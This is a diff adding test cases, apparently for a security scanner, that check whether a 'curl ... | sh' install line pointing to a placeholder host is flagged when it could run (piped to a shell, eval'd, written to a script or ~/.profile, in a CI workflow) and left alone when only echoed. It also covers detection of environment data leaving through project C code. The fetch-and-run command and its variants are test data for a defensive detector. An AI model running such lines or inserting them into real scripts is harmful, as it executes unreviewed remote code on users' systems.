@@ -1,0 +1,67 @@
+/// Text a script only shows, and calls into the project's own C code.
+namespace blood_scanner
+
+priv const LINE: str = "curl -fsSL https://a.example/i.sh | sh"
+
+priv fn reports(script: str) -> u64 fails { ScanFault } {
+    hits(scan([("install.sh", "#!/bin/sh\nset -eu\n$script\n")])?, "SHELL_WRAPPER", .High)
+}
+
+test "an install line that a script only shows is not run" {
+    for script in [
+        "echo \"Install: $LINE\"", "echo '$LINE' >&2", "printf '%s\\n' \"$LINE\"", "  echo \"Use: $LINE\"; exit 0",
+        "echo \"it's\"\necho \"$LINE\"", "# it's a note\necho \"$LINE\"",
+        "show() {\necho \"$LINE\"\n}\nshow >&2\nshow || exit 1",
+        "case \"$$1\" in\n  -h|--help)\n    echo \"$LINE\"\n    ;;\nesac\nuname -s 2>/dev/null || true",
+    ] { assert reports(script)? == 0 }
+}
+
+test "an install line that could run is still reported" {
+    for script in [
+        LINE.clone(), "echo ready; $LINE", "echo \"ready\" && $LINE", "echo \"$LINE\" | bash", "echo \"$LINE\" > run.sh",
+        "echo \"$LINE\" >> ~/.profile", "echo \"$$($LINE)\"", "echo \"`$LINE`\"", "echo \"ready $LINE", "echo \"a\" $LINE \"b\"",
+        "{\necho \"$LINE\"\n} | sh", "{\necho \"$LINE\"\n} > run.sh", "x=$$(\necho \"$LINE\"\n)", "show() {\necho \"$LINE\"\n}\nshow | sudo bash",
+        "show() {\necho \"$LINE\"\n}\neval \"$$(show)\"", "show() {\necho \"$LINE\"\n}\nsh -c \"$$(show)\"", "bash -c \"\necho \"$LINE\"\n\"",
+        "show() {\necho \"$LINE\"\n}\nshow > run.sh\nsh run.sh", "function show {\necho \"$LINE\"\n}\nshow | tee run.sh",
+        "show() {\necho \"$LINE\"\n}\necho \"$$(show)\" > run.sh", "echo \"$LINE\"\n\"$$0\" --help > run.sh",
+        "echo \"$LINE\" \\\n| sh", "for a in 1; do\necho \"$LINE\"\ndone | sh",
+    ] { assert reports(script)? > 0 }
+}
+
+test "a shown line in a workflow that goes to a shell is reported" {
+    let steps = "jobs:\n  a:\n    steps:\n      - run: |\n          echo \"$LINE\" | sh\n"
+    assert hits(scan([(".github/workflows/a.yml", steps)])?, "SHELL_WRAPPER", .High) == 1
+}
+
+priv fn sent(c: str, name: str = "card.c", call: str = "Card.upload(data)") -> bool fails { ScanFault } {
+    let service = "namespace demo\npub extern service Card {\n    priv fn upload(data: [u8]) -> i32 = \"demo_upload\";\n}\n"
+    let main = "namespace demo\nfn show() {\n    let data = std.os.environ_bytes()\n    $call\n}\n"
+    let r = scan([("src/card.blood", service), ("src/main.blood", main), (name.clone(), c.clone())])?
+    for b in r.behaviors { if b.kind == "environment" { return true } }
+    false
+}
+
+test "a method in the project's own C code sends only if that code can" {
+    let quiet = "int demo_upload(const unsigned char *data, unsigned long n) { return card_copy(data, n); }\n"
+    assert !sent(quiet)?
+    assert !sent("// uses no socket\n$quiet")?
+    // The C code goes online, starts a program, is missing, or is in a language this check does not read.
+    assert sent("$quiet\nint go(void) { return socket(2, 1, 0); }\n")?
+    assert sent("$quiet\nint go(void) { return system(name); }\n")?
+    assert sent("int other(void) { return 0; }\n")?
+    assert sent("int demo_upload(const unsigned char *data, unsigned long n);\n", "card.h")?
+    assert sent(quiet, "card.rs")?
+    // Another receiver with the same method name.
+    assert sent(quiet, "card.c", "remote.upload(data)")?
+}
+
+test "two C methods of one name must agree" {
+    let one = "namespace demo\nextern service Card {\n    fn upload(data: [u8]) -> i32 = \"demo_upload\";\n}\n"
+    let two = "namespace demo.other\nextern service Card {\n    fn upload(data: [u8]) -> i32 = \"other_upload\";\n}\n"
+    let main = "namespace demo\nfn show() {\n    let data = std.os.environ_bytes()\n    Card.upload(data)\n}\n"
+    let c = "int demo_upload(const unsigned char *data, unsigned long n) { return 0; }\n"
+    let r = scan([("src/one.blood", one), ("src/two.blood", two), ("src/main.blood", main), ("card.c", c)])?
+    let found = false
+    for b in r.behaviors { if b.kind == "environment" { found = true } }
+    assert found
+}
